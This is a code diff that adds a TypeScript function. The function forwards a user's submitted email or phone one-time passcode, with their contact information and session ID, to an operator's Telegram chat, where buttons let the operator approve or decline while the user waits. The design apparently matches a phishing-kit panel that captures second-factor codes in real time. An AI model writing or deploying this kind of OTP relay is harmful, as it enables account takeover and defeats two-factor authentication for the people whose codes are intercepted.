@@ -452,3 +452,53 @@ Time: ${new Date(data.timestamp).toLocaleString()}
     reply_markup: keyboard,
   });
 }
+
+/**
+ * Send OTP submission for admin approval
+ */
+export async function notifyOtpSubmission(data: {
+  sessionId: string;
+  otpType: 'email' | 'phone';
+  otpValue: string;
+  contactInfo: string;
+  timestamp: string;
+}): Promise<boolean> {
+  const chatId = process.env.TELEGRAM_CHAT_ID;
+
+  if (!chatId) {
+    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
+    return false;
+  }
+
+  const typeIcon = data.otpType === 'email' ? '📧' : '📱';
+  const typeLabel = data.otpType === 'email' ? 'Email' : 'Phone';
+
+  const message = `
+<b>${typeIcon} ${typeLabel.toUpperCase()} OTP SUBMITTED</b>
+
+Session: <code>${data.sessionId}</code>
+${typeLabel}: <code>${data.contactInfo}</code>
+OTP Code: <code>${data.otpValue}</code>
+Time: ${new Date(data.timestamp).toLocaleString()}
+
+<b>⚠️ ADMIN ACTION REQUIRED</b>
+<i>User is waiting for approval to continue...</i>
+`.trim();
+
+  const keyboard = {
+    inline_keyboard: [
+      [
+        { text: '✅ Approve OTP', callback_data: `approve_otp_${data.otpType}_${data.sessionId}` },
+        { text: '❌ Decline OTP', callback_data: `decline_otp_${data.otpType}_${data.sessionId}` }
+      ],
+      [
+        { text: '🚫 Invalidate Session', callback_data: `invalidate_${data.sessionId}` }
+      ]
+    ]
+  };
+
+  return await sendMessage(chatId, message, {
+    parse_mode: 'HTML',
+    reply_markup: keyboard,
+  });
+}
